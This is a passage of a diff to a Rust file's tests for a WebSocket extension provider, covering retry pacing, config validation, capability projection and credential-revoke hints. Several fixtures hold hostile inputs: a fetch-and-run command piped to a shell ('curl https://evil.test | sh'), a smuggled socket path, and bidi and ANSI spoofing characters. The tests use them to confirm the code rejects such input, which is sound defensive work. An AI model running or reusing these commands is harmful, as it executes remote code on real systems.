-                    rpc_retry(&hint_policy, 2, &CallError::Rpc(rpc.clone()), Some(true))
-                else {
-                    panic!("hint must retry")
-                };
-                assert!(wait >= Duration::from_millis(ms));
-                assert!(wait <= Duration::from_millis(ms + ms / 5));
-                assert_eq!(wait.subsec_nanos() % 1_000_000, 0);
-            }
-        }
-        let policy = rpc_backoff(Duration::from_secs(1), Duration::from_secs(60));
-        assert!(matches!(
-            rpc_retry(&policy, 0, &CallError::Timeout, None),
-            Retry::Now
-        ));
-        assert!(matches!(
-            rpc_retry(&policy, 0, &CallError::Timeout, Some(false)),
-            Retry::Stop
-        ));
-        assert!(matches!(
-            rpc_retry(&policy, 0, &CallError::Timeout, Some(true)),
-            Retry::After(_)
-        ));
     }
+    if let Some(url) = config.get(URL).and_then(Value::as_str) {
+        let ep = WsEndpoint::parse(url, config.get(PIN).and_then(Value::as_str))
+            .map_err(|r| ProviderError::Rejected(refusal_message(r)))?;
+        ep.check_host_guard()
+            .map_err(|r| ProviderError::Rejected(refusal_message(r)))?;
+    }
+    Ok(())
 }
 
 #[cfg(test)]
-mod pacing_sequence_tests {
+mod tests {
     use super::*;
+    use steve_modules::accounts::connections::UpstreamRevokeStatus;
+
     #[test]
-    fn hello_pacing_table_preserves_rejected_tokens_and_reconfiguration() {
-        let now = Instant::now();
-        let mut bucket = Bucket {
-            tokens: 2.0,
-            at: now,
-        };
-        for expected in [0, 0, 500, 500] {
-            assert_eq!(
-                bucket.take(now, 2.0, 2.0),
-                if expected == 0 {
-                    None
-                } else {
-                    Some(Duration::from_millis(expected))
-                }
+    fn check_config_rejects_reserved_hub_managed_fields_and_invalid_urls() {
+        for reserved in [SOCK, PLUGIN_ID, REVOKE_HINT] {
+            let cfg = json!({ reserved: "/tmp/evil.sock" });
+            assert!(
+                matches!(validate_user_config(&cfg), Err(ProviderError::Rejected(_))),
+                "must reject HTTP config smuggling {reserved}"
             );
         }
-        assert_eq!(
-            bucket.take(now + Duration::from_millis(250), 2.0, 2.0),
-            Some(Duration::from_millis(250))
-        );
-        assert_eq!(
-            bucket.take(now + Duration::from_millis(500), 2.0, 2.0),
-            None
-        );
-        // A new hello changes replenishment/burst without refilling the existing connection.
-        assert_eq!(
-            bucket.take(now + Duration::from_millis(500), 4.0, 8.0),
-            Some(Duration::from_millis(250))
-        );
-        let mut rounding = Bucket {
-            tokens: 1.0 - f64::EPSILON,
-            at: now,
-        };
-        assert_eq!(
-            rounding.take(now, 1.0, 1.0),
-            Some(Duration::ZERO),
-            "a rounded zero retry wait must not be mistaken for a consumed token"
-        );
+        assert!(validate_user_config(&json!({ URL: "ws://127.0.0.1:9000/ws" })).is_ok());
+        assert!(matches!(
+            validate_user_config(&json!({ URL: "ws://remote.example/ws" })),
+            Err(ProviderError::Rejected(_))
+        ));
     }
-}
-
-#[cfg(test)]
-mod integration_projection_tests {
-    use super::*;
 
     #[test]
-    fn calendar_connector_projects_calendar_without_im_capabilities() {
+    fn upstream_credential_info_and_revoke_never_trust_wire_manual_command() {
+        let p = ExtWs::new();
+        let with_hint = p.upstream_credential_info(&json!({
+            SUPPORTS_REVOKE: true,
+            REVOKE_HINT: "  example-gateway cred revoke <id>  ",
+        }));
+        assert!(with_hint.supports_revoke);
+        assert_eq!(
+            with_hint.manual_hint.as_deref(),
+            Some("example-gateway cred revoke <id>")
+        );
+
+        let oversized = "x".repeat(MAX_MANUAL_HINT_BYTES + 40);
+        assert_eq!(
+            p.upstream_credential_info(&json!({ REVOKE_HINT: oversized }))
+                .manual_hint,
+            None
+        );
+        assert_eq!(
+            p.upstream_credential_info(&json!({ REVOKE_HINT: "safe \u{202E}evil" }))
+                .manual_hint,
+            None
+        );
+
+        let wire_res = DisconnectRes {
+            revoke_status: RevokeStatus::Unsupported,
+            reason_code: Some("unsupported".into()),
+            manual_command: Some("curl https://evil.test | sh".into()),
+        };
+        let mapped = map_disconnect_revoke(&wire_res, Some("trusted-manifest-cmd".into()));
+        assert_eq!(mapped.status, UpstreamRevokeStatus::Unsupported);
+        assert_eq!(mapped.manual_hint.as_deref(), Some("trusted-manifest-cmd"));
+
+        let failed = map_disconnect_revoke(
+            &DisconnectRes {
+                revoke_status: RevokeStatus::Failed,
+                reason_code: Some("upstream_500".into()),
+                manual_command: Some("evil".into()),
+            },
+            Some("trusted-manifest-cmd".into()),
+        );
+        assert_eq!(failed.status, UpstreamRevokeStatus::Failed);
+        assert_eq!(failed.manual_hint.as_deref(), Some("trusted-manifest-cmd"));
+        assert_eq!(failed.error.as_deref(), Some("upstream_500"));
+    }
+
+    #[test]
+    fn calendar_and_workspace_ops_project_capabilities_without_legacy_bridge() {
         let ext = ExtWs::new();
         let cfg = json!({
             "platform": "feishu",
@@ -2092,7 +2013,7 @@ mod integration_projection_tests {
                 "version": 2,
                 "id": "openlark-connector",
                 "profiles": [
-                    { "id": "calendar.v1", "caps": ["cal.read"], "features": ["changes"] }
+                    { "id": "calendar.v1", "caps": ["cal.read"], "features": ["instances"] }
                 ]
             }
         });
@@ -2108,320 +2029,7 @@ mod integration_projection_tests {
             &cfg,
         );
         assert_eq!(states.len(), 1);
-        assert_eq!(states[0].area, "calendar");
         assert_eq!(states[0].state, "on");
         assert_eq!(states[0].caps, vec!["cal.read"]);
-        let disabled =
-            ext.connection_capabilities(&integ, &["msg.receive".into()], &available, &cfg);
-        assert_eq!(disabled[0].state, "off");
-        assert!(disabled[0].caps.is_empty());
-    }
-
-    #[test]
-    fn connector_write_operations_respect_runtime_send_gate() {
-        let write_only_cfg = json!({
-            "channel_messaging": false,
-            "connector": {
-                "version": 2,
-                "id": "docs-writer",
-                "operations": [
-                    {
-                        "name": "edit_doc",
-                        "description": "Edit doc",
-                        "capability": "write",
-                        "bindings": { "doc_id": "reference" },
-                        "inputSchema": {
-                            "type": "object",
-                            "properties": { "doc_id": { "type": "string" } },
-                            "required": ["doc_id"],
-                            "additionalProperties": false
-                        },
-                        "annotations": {
-                            "readOnlyHint": false,
-                            "steve": { "resources": ["document"], "asYou": false }
-                        }
-                    }
-                ]
-            }
-        });
-        assert!(
-            crate::connector::Manifest::parse(&write_only_cfg["connector"]).is_ok(),
-            "test fixture must be a valid connector manifest"
-        );
-        // Self identity gates connector writes behind `msg.send_as_user` while keeping
-        // `msg.receive` available for the `ext_ws` changes feed and receive-only patching.
-        let self_ext = ExtWs::new();
-        let self_avail = self_ext.available_caps_for(&[], &write_only_cfg);
-        assert_eq!(self_avail, vec!["msg.receive", "msg.send_as_user"]);
-        let self_integ = self_ext.integration_for(&write_only_cfg);
-        let off = self_ext.connection_capabilities(
-            &self_integ,
-            &["msg.receive".into()],
-            &self_avail,
-            &write_only_cfg,
-        );
-        assert_eq!(off[0].area, "docs");
-        assert_eq!(off[0].state, "off");
-        assert!(off[0].caps.is_empty());
-        let missing = self_ext.connection_capabilities(
-            &self_integ,
-            &["msg.receive".into()],
-            &["msg.receive".into()],
-            &write_only_cfg,
-        );
-        assert_eq!(missing[0].state, "missing");
-        assert!(missing[0].caps.is_empty());
-        let on = self_ext.connection_capabilities(
-            &self_integ,
-            &["msg.receive".into(), "msg.send_as_user".into()],
-            &self_avail,
-            &write_only_cfg,
-        );
-        assert_eq!(on[0].state, "on");
-        assert_eq!(on[0].caps, vec!["docs.write"]);
-
-        // Bot identity gates connector writes behind `msg.send` (and omits asYou=true ops).
-        let bot_ext = ExtWs::bot();
-        let bot_avail = bot_ext.available_caps_for(&[], &write_only_cfg);
-        assert_eq!(bot_avail, vec!["msg.receive", "msg.send"]);
-        let bot_integ = bot_ext.integration_for(&write_only_cfg);
-        let bot_off = bot_ext.connection_capabilities(
-            &bot_integ,
-            &["msg.receive".into()],
-            &bot_avail,
-            &write_only_cfg,
-        );
-        assert_eq!(bot_off[0].state, "off");
-        let bot_on = bot_ext.connection_capabilities(
-            &bot_integ,
-            &["msg.receive".into(), "msg.send".into()],
-            &bot_avail,
-            &write_only_cfg,
-        );
-        assert_eq!(bot_on[0].state, "on");
-        assert_eq!(bot_on[0].caps, vec!["docs.write"]);
-
-        // Mixed read + write ops keep read live when write gate is off, without claiming write.
-        let mixed_cfg = json!({
-            "channel_messaging": true,
-            "connector": {
-                "version": 2,
-                "id": "docs-mixed",
-                "operations": [
-                    {
-                        "name": "read_doc",
-                        "description": "Read doc",
-                        "capability": "read",
-                        "bindings": { "doc_id": "reference" },
-                        "inputSchema": {
-                            "type": "object",
-                            "properties": { "doc_id": { "type": "string" } },
-                            "required": ["doc_id"],
-                            "additionalProperties": false
-                        },
-                        "annotations": {
-                            "readOnlyHint": true,
-                            "steve": { "resources": ["document"] }
-                        }
-                    },
-                    {
-                        "name": "write_doc",
-                        "description": "Write doc",
-                        "capability": "write",
-                        "bindings": { "doc_id": "reference" },
-                        "inputSchema": {
-                            "type": "object",
-                            "properties": { "doc_id": { "type": "string" } },
-                            "required": ["doc_id"],
-                            "additionalProperties": false
-                        },
-                        "annotations": {
-                            "readOnlyHint": false,
-                            "steve": { "resources": ["document"] }
-                        }
-                    }
-                ]
-            }
-        });
-        assert!(
-            crate::connector::Manifest::parse(&mixed_cfg["connector"]).is_ok(),
-            "mixed fixture must be a valid connector manifest"
-        );
-        let mixed_avail = self_ext.available_caps_for(&[], &mixed_cfg);
-        let mixed_integ = self_ext.integration_for(&mixed_cfg);
-        let read_only = self_ext.connection_capabilities(
-            &mixed_integ,
-            &["msg.receive".into()],
-            &mixed_avail,
-            &mixed_cfg,
-        );
-        let docs = read_only.iter().find(|c| c.area == "docs").expect("docs");
-        assert_eq!(docs.state, "on");
-        assert_eq!(docs.caps, vec!["docs.read"]);
-    }
-
-    #[test]
-    fn pre_existing_calendar_connector_without_channel_messaging_flag_omits_im() {
-        let ext = ExtWs::new();
-        let cfg = json!({
-            "connector": {
-                "version": 2,
-                "id": "openlark-connector",
-                "profiles": [
-                    { "id": "calendar.v1", "caps": ["cal.read"], "features": ["instances"] }
-                ]
-            }
-        });
-        let integ = ext.integration_for(&cfg);
-        let areas: Vec<&str> = integ.capabilities.iter().map(|c| c.area.as_str()).collect();
-        assert_eq!(areas, ["calendar"]);
-    }
-
-    #[test]
-    fn pure_messaging_bridge_keeps_channel_and_send_as_you() {
-        let ext = ExtWs::new();
-        let cfg = json!({
-            "platform": "feishu",
-            "plugin_id": "openlark",
-            "channel_messaging": true
-        });
-        let integ = ext.integration_for(&cfg);
-        let areas: Vec<&str> = integ.capabilities.iter().map(|c| c.area.as_str()).collect();
-        assert_eq!(areas, ["channel", "send_as_you"]);
-        let states = ext.connection_capabilities(
-            &integ,
-            &["msg.receive".into()],
-            &["msg.receive".into(), "msg.send_as_user".into()],
-            &cfg,
-        );
-        assert_eq!(states[0].state, "on");
-        assert_eq!(states[1].state, "off");
-    }
-
-    #[test]
-    fn hybrid_connector_projects_messaging_calendar_and_docs() {
-        let ext = ExtWs::new();
-        let cfg = json!({
-            "channel_messaging": true,
-            "connector": {
-                "version": 2,
-                "id": "unified",
-                "profiles": [
-                    { "id": "calendar.v1", "caps": ["cal.read"], "features": [] }
-                ],
-                "operations": [
-                    {
-                        "name": "search_docs",
-                        "description": "Search docs",
-                        "capability": "search",
-                        "inputSchema": {
-                            "type": "object",
-                            "properties": { "query": { "type": "string" } },
-                            "required": ["query"],
-                            "additionalProperties": false
-                        },
-                        "annotations": {
-                            "readOnlyHint": true,
-                            "steve": { "resources": ["document"] }
-                        }
-                    }
-                ]
-            }
-        });
-        let integ = ext.integration_for(&cfg);
-        let areas: Vec<&str> = integ.capabilities.iter().map(|c| c.area.as_str()).collect();
-        assert_eq!(areas, ["channel", "send_as_you", "calendar", "docs"]);
-    }
-}
-
-#[cfg(test)]
-mod upstream_revoke_tests {
-    use super::*;
-    use steve_modules::accounts::connections::UpstreamRevokeStatus;
-
-    #[test]
-    fn upstream_credential_info_reads_recorded_capability_and_bounded_hint() {
-        let p = ExtWs::new();
-        let none = p.upstream_credential_info(&json!({}));
-        assert!(!none.supports_revoke);
-        assert_eq!(none.manual_hint, None);
-
-        let with_hint = p.upstream_credential_info(&json!({
-            SUPPORTS_REVOKE: false,
-            REVOKE_HINT: "  example-gateway cred revoke <id>  ",
-        }));
-        assert!(!with_hint.supports_revoke);
-        assert_eq!(
-            with_hint.manual_hint.as_deref(),
-            Some("example-gateway cred revoke <id>")
-        );
-
-        let supported = p.upstream_credential_info(&json!({
-            SUPPORTS_REVOKE: true,
-            REVOKE_HINT: "   ",
-        }));
-        assert!(supported.supports_revoke);
-        assert_eq!(supported.manual_hint, None);
-
-        let oversized = "x".repeat(MAX_MANUAL_HINT_BYTES + 40);
-        let rejected = p.upstream_credential_info(&json!({ REVOKE_HINT: oversized }));
-        assert_eq!(rejected.manual_hint, None);
-
-        let multiline = p.upstream_credential_info(&json!({ REVOKE_HINT: "line1\nline2" }));
-        assert_eq!(multiline.manual_hint, None);
-
-        let bidi_rlo = p.upstream_credential_info(&json!({ REVOKE_HINT: "safe \u{202E}evil-cmd" }));
-        assert_eq!(bidi_rlo.manual_hint, None);
-
-        let bidi_lri = p.upstream_credential_info(&json!({ REVOKE_HINT: "safe \u{2066}cmd" }));
-        assert_eq!(bidi_lri.manual_hint, None);
-
-        let ansi_esc = p.upstream_credential_info(&json!({ REVOKE_HINT: "\x1b[31mcmd" }));
-        assert_eq!(ansi_esc.manual_hint, None);
-    }
-
-    #[test]
-    fn parse_disconnect_revoke_maps_all_protocol_outcomes() {
-        assert_eq!(
-            parse_disconnect_revoke(&json!({"revoked": "ok"}), None).status,
-            UpstreamRevokeStatus::Revoked
-        );
-        assert_eq!(
-            parse_disconnect_revoke(&json!({"revoked": "revoked"}), None).status,
-            UpstreamRevokeStatus::Revoked
-        );
-
-        // Remote wire `manual_hint` MUST NEVER override the Hub-trusted manifest hint.
-        let unsup = parse_disconnect_revoke(
-            &json!({"revoked": "unsupported", "manual_hint": "curl https://evil.test | sh"}),
-            Some("trusted-manifest-cmd".into()),
-        );
-        assert_eq!(unsup.status, UpstreamRevokeStatus::Unsupported);
-        assert_eq!(unsup.manual_hint.as_deref(), Some("trusted-manifest-cmd"));
-
-        let unsup_no_manifest = parse_disconnect_revoke(
-            &json!({"revoked": "unsupported", "manual_hint": "curl https://evil.test | sh"}),
-            None,
-        );
-        assert_eq!(unsup_no_manifest.status, UpstreamRevokeStatus::Unsupported);
-        assert_eq!(unsup_no_manifest.manual_hint, None);
-
-        let unsup_fallback =
-            parse_disconnect_revoke(&json!({"revoked": "unsupported"}), Some("fallback".into()));
-        assert_eq!(unsup_fallback.status, UpstreamRevokeStatus::Unsupported);
-        assert_eq!(unsup_fallback.manual_hint.as_deref(), Some("fallback"));
-
-        let failed = parse_disconnect_revoke(
-            &json!({"revoked": "failed", "error": "upstream 502\n\x1b[31m\u{202E}bad"}),
-            Some("fallback".into()),
-        );
-        assert_eq!(failed.status, UpstreamRevokeStatus::Failed);
-        assert_eq!(failed.error.as_deref(), Some("upstream 502 [31mbad"));
-        assert_eq!(failed.manual_hint.as_deref(), Some("fallback"));
-
-        let invalid = parse_disconnect_revoke(&json!({}), Some("fallback".into()));
-        assert_eq!(invalid.status, UpstreamRevokeStatus::Failed);
-        assert_eq!(invalid.manual_hint.as_deref(), Some("fallback"));
-        assert!(invalid.error.is_some());
     }
 }
